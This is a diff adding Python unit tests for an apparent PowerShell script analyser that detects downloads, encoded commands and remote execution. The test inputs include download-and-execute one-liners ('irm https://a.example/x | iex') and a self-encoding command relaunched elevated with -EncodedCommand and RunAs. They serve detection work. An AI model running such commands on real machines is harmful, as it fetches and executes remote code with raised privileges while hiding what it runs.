@@ -430,3 +430,28 @@ def test_a_value_found_just_before_leaving_a_loop():
     code = "foreach ($x in 'a','b') { if (Test-Path $x) { $found = $x; break } }\nirm https://a.example/$found"
     event = pick(read("powershell", code), "download")[0]
     assert {event.url, *event.others} >= {"https://a.example/a", "https://a.example/b"}
+
+
+def test_a_command_that_the_script_encodes_itself_in_plain_sight():
+    code = (
+        "$c = \"irm 'https://a.example/x' | iex\"\n$e = [Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes($c))\n"
+        "Start-Process powershell -ArgumentList '-EncodedCommand', $e -Verb RunAs"
+    )
+    events = read("powershell", code)
+    assert urls(events, "execute")[-1] == "https://a.example/x"
+    assert "encoded_command" not in acts(events)
+
+
+def test_an_encoded_command_that_i_do_not_know_is_only_a_gap():
+    events = read("powershell", "powershell -EncodedCommand $(Get-It)")
+    assert (acts(events), [e.text for e in pick(events, "execute")]) == ([], [None])
+
+
+def test_errors_and_labels_never_leave_the_reader():
+    code = (
+        ":out foreach ($a in 1, 2) { switch ($a) { 1 { continue out } 2 { break out } } }\n"
+        "function f { if (1) { throw 'a' } }\nfunction g { try { f } finally { f } }\nirm https://a.example/x | iex"
+    )
+    events = read("powershell", code)
+    assert urls(events, "execute") == ["https://a.example/x"]
+    assert not gaps(events)
